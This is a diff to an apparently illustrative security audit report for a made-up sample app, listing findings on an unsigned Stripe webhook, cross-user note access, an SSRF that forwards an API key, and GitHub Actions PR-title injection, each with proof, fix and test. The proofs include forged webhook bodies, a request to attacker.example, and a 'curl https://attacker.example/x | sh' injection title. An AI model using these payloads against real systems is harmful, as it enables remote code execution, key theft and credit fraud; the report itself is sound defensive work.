@@ -17,7 +17,7 @@ A finished report for the made-up repo in [sample-app/](sample-app/), so a first
 - **Impact:** POSTing a fake `checkout.session.completed` event grants 100 credits to any user id.
 - **Trace:** the handler parses `req.json()` at `:5` and acts on `event.type` at `:6`; nothing verifies the `Stripe-Signature` header, so the event can come from anyone. `client_reference_id` comes from the body.
 - **Guards checked:** no middleware in the repo; no `constructEvent` anywhere (`rg constructEvent` is empty); no idempotency record.
-- **Proof:** `POST /api/stripe` with body `{"type":"checkout.session.completed","data":{"object":{"client_reference_id":"<victim id>"}}}` returns `ok` and calls `add_credits`.
+- **Proof:** attack: `POST /api/stripe` with body `{"type":"checkout.session.completed","data":{"object":{"client_reference_id":"<victim id>"}}}` and no `Stripe-Signature` → returns `ok` and calls `add_credits`; control: the same body with an invalid signature → should return 400 and grant nothing, and returns `ok` today. Verdict: not run (read-only review).
 - **Fix:** read the raw body with `await req.text()`, verify with `stripe.webhooks.constructEvent(raw, signature, secret)`, and store processed event ids under a unique constraint.
 - **Test to add:** an unsigned POST returns 400 and grants nothing; the same signed event twice grants once.
 
@@ -28,7 +28,7 @@ A finished report for the made-up repo in [sample-app/](sample-app/), so a first
 - **Impact:** reads every other user's notes by id.
 - **Trace:** `requireUser` at `:5` proves the caller is signed in, not that they own the note. The query at `:6` uses the service-role client, which bypasses the RLS policy at `supabase/migrations/001_notes.sql:3`, and filters only by `params.id`.
 - **Guards checked:** the RLS policy exists but does not apply to the service-role key; no owner comparison in the handler.
-- **Proof:** user B requests `GET /api/notes/<user A's note id>` and receives it.
+- **Proof:** attack: user B requests `GET /api/notes/<user A's note id>` → receives it; control: user B requests one of B's own note ids → receives it. The same answer for both is the bug. Verdict: not run (read-only review).
 - **Fix:** query with `userClient(token)` so RLS applies, or add `.eq("owner_id", user.id)`.
 - **Test to add:** two users; B requesting A's note gets 404.
 
@@ -39,7 +39,7 @@ A finished report for the made-up repo in [sample-app/](sample-app/), so a first
 - **Impact:** the server fetches a caller-chosen URL with `Authorization: Bearer <PREVIEW_API_KEY>`, so pointing it at an attacker's server hands over the key; it can also reach internal hosts.
 - **Trace:** `body.url` from `:5` goes straight into `fetch` at `:6`, redirects followed by default.
 - **Guards checked:** no scheme or host allow-list, no private-range block.
-- **Proof:** `POST /api/preview {"url":"https://attacker.example/"}` and the attacker's log shows the key.
+- **Proof:** attack: `POST /api/preview {"url":"https://attacker.example/"}` → the attacker's log shows the key; control: the same request with an allow-listed URL → fetched with the key, as intended. Verdict: not run (read-only review).
 - **Fix:** allow-list hosts, refuse private ranges after resolution, set `redirect: "manual"`, and never forward the key to a caller-chosen host.
 - **Test to add:** a non-allow-listed host and a URL that redirects to `169.254.169.254` are both refused.
 
@@ -50,7 +50,7 @@ A finished report for the made-up repo in [sample-app/](sample-app/), so a first
 - **Impact:** a title such as `"; curl https://attacker.example/x | sh; echo "` runs in the base repository's context with `pull-requests: write` and the job's token.
 - **Trace:** `pull_request_target` runs with base-repo permissions; `${{ github.event.pull_request.title }}` is pasted into the script text at `:9` before the shell parses it.
 - **Guards checked:** no `env:` indirection for the title; the token is in scope at `:11`.
-- **Proof:** a PR with the title above executes the command in the job log.
+- **Proof:** attack: a PR with the title above → the command runs in the job log; control: a PR titled `fix typo` → labelled, no command runs. Verdict: not run (read-only review).
 - **Fix:** pass the title through `env: TITLE: ${{ github.event.pull_request.title }}` and use `"$TITLE"`.
 - **Test to add:** a PR titled with shell metacharacters is labelled or not, and the log shows no command ran.
 
@@ -111,6 +111,8 @@ A finished report for the made-up repo in [sample-app/](sample-app/), so a first
 ## Coverage
 
 - Read in full: every file in `sample-app/` (14).
+- Passes: 1; stopped by SMALL repo, one pass (every file read in full).
+- Dismissal review: same session (SMALL); 5 upheld, 0 narrowed, 0 overturned, 0 unresolved.
 - Classes with no candidates: authn (`getUser` verifies tokens server-side at `lib/session.ts:5`), injection beyond the rpc call, secrets, llm, mobile, abuse, errors.
 
 ## Next run
